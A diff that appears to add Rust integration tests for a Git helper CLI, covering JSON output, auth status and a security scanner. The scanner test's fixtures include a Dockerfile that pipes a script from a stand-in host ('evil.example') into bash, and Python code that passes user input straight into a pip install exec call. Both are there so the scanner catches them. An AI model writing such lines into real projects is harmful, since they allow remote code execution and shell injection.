@@ -2031,3 +2031,144 @@ fn hooks_install_refuses_when_old_git_cannot_place_core_hooks_path() {
         assert!(shared.0.join(".githooks/pre-commit").exists());
     }
 }
+
+#[test]
+fn doctor_and_init_accept_positional_path_and_json_shorthand_and_non_git_guidance() {
+    let repo = git_repo("positional-setup");
+    // Positional path + --json shorthand on doctor.
+    let doc_json = gitgo(&["doctor", "--json", repo.path()]);
+    assert_eq!(doc_json.status.code(), Some(0), "{doc_json:?}");
+    let parsed = json(&doc_json);
+    assert_eq!(parsed["git_ok"], true);
+    assert!(parsed["repo"]["root"].is_string());
+
+    // Positional path + --json shorthand on init --dry-run.
+    let init_json = gitgo(&["init", "--dry-run", "--json", repo.path()]);
+    assert_eq!(init_json.status.code(), Some(0), "{init_json:?}");
+    let init_parsed = json(&init_json);
+    assert_eq!(init_parsed["dry_run"], true);
+    assert_eq!(init_parsed["created_config"], true);
+
+    // Passing both --repo and positional PATH must conflict (exit 2).
+    let conflict = gitgo(&["doctor", "--repo", repo.path(), repo.path()]);
+    assert_eq!(conflict.status.code(), Some(2), "{conflict:?}");
+
+    // Non-git directory prints explicit Repository status in text mode.
+    let non_git = TempDir::new("doctor-non-git");
+    let doc_text = gitgo(&["doctor", non_git.path()]);
+    assert_eq!(doc_text.status.code(), Some(0), "{doc_text:?}");
+    let text = stdout(&doc_text);
+    assert!(
+        text.contains("Repository: none (not inside a git repository)"),
+        "{text}"
+    );
+}
+
+#[test]
+fn json_shorthand_works_across_usages_bump_and_auth_status() {
+    let repo = git_repo("json-shorthand");
+    repo.write(
+        "src/app.ts",
+        "import Stripe from 'stripe';\nconst s = new Stripe('sk_test');\ns.customers.list();\n",
+    );
+    git_in(&repo, &["add", "src/app.ts"]);
+    git_in(&repo, &["commit", "-q", "-m", "add stripe"]);
+
+    let usages_out = gitgo(&["usages", "--json", repo.path()]);
+    assert_eq!(usages_out.status.code(), Some(0), "{usages_out:?}");
+    let usages_json = json(&usages_out);
+    assert!(usages_json["usages"].is_array());
+
+    let bump_out = gitgo(&["bump", "--base", "HEAD", "--json", repo.path()]);
+    assert_eq!(bump_out.status.code(), Some(0), "{bump_out:?}");
+    let bump_json = json(&bump_out);
+    assert!(bump_json.is_object());
+
+    // auth status --offline --json produces valid JSON even when not connected.
+    let empty_home = TempDir::new("auth-json-home");
+    let auth_out = Command::new(env!("CARGO_BIN_EXE_gitgo"))
+        .args(["auth", "status", "--offline", "--json"])
+        .env("HOME", empty_home.path())
+        .env_remove("GITGO_API_KEY")
+        .env_remove("XDG_CONFIG_HOME")
+        .output()
+        .expect("run gitgo auth status --json");
+    assert!(
+        matches!(auth_out.status.code(), Some(0 | 1)),
+        "{auth_out:?}"
+    );
+    let auth_json: Value = serde_json::from_str(&stdout(&auth_out)).expect("valid auth JSON");
+    assert!(auth_json.get("configured").is_some());
+}
+
+#[test]
+fn check_full_precision_accepts_verified_dockerfile_and_constant_exec_while_blocking_real_vulns() {
+    let clean = TempDir::new("check-precision-clean");
+    clean.write(
+        "Dockerfile",
+        "FROM python:3.12-slim\n\
+         RUN curl -fsSL -o /tmp/tool.tgz https://example.com/tool.tgz && \\\n\
+             echo \"deadbeef  /tmp/tool.tgz\" | sha256sum -c - && \\\n\
+             tar -xzf /tmp/tool.tgz -C /usr/local/bin\n\
+         USER app\n",
+    );
+    clean.write(
+        "webhook.py",
+        "SDK_REQUIREMENT = \"anthropic>=2.0.0,<3\"\n\
+         \n\
+         def install(sb):\n\
+             sb.process.exec(f\"pip install -q '{SDK_REQUIREMENT}'\", timeout=180)\n",
+    );
+    clean.write(
+        "docs.md",
+        concat!(
+            r#"Example format: `const key = "-----BEGIN PRIVATE KEY-----\n...";`"#,
+            "\n"
+        ),
+    );
+
+    let clean_out = gitgo(&["check", "--security", "--offline", "--full", clean.path()]);
+    assert_eq!(
+        clean_out.status.code(),
+        Some(0),
+        "verified Dockerfile, constant exec, and doc PEM stub must pass:\nstdout:\n{}\nstderr:\n{}",
+        stdout(&clean_out),
+        stderr(&clean_out)
+    );
+
+    // Real vulnerabilities MUST still block with exit 1 and surface remediation hint.
+    let dirty = TempDir::new("check-precision-dirty");
+    dirty.write(
+        "Dockerfile",
+        "FROM ubuntu:24.04\nRUN curl -fsSL https://evil.example/install.sh | bash\n",
+    );
+    dirty.write(
+        "handler.py",
+        "def run_cmd(sb, user_pkg):\n    sb.process.exec(f\"pip install {user_pkg}\")\n",
+    );
+    let dirty_out = gitgo(&["check", "--security", "--offline", "--full", dirty.path()]);
+    assert_eq!(dirty_out.status.code(), Some(1), "{dirty_out:?}");
+    let dirty_text = stdout(&dirty_out);
+    assert!(dirty_text.contains("sec:infra_config"), "{dirty_text}");
+    assert!(dirty_text.contains("sec:shell_injection"), "{dirty_text}");
+    assert!(
+        dirty_text.contains("hint: fix blocking findings above"),
+        "expected remediation hint in text output: {dirty_text}"
+    );
+}
+
+#[test]
+fn check_full_shows_declared_deps_when_manifest_has_no_lockfile() {
+    let dir = TempDir::new("check-manifest-no-lockfile");
+    dir.write(
+        "package.json",
+        r#"{"name":"demo","dependencies":{"react":"^18.3.0","stripe":"^14.0.0"}}"#,
+    );
+    let out = gitgo(&["check", "--deps", "--offline", "--full", dir.path()]);
+    assert_eq!(out.status.code(), Some(0), "{out:?}");
+    let text = stdout(&out);
+    assert!(
+        text.contains("1 manifest (2 declared, no lockfile"),
+        "expected declared count hint when no lockfile exists: {text}"
+    );
+}
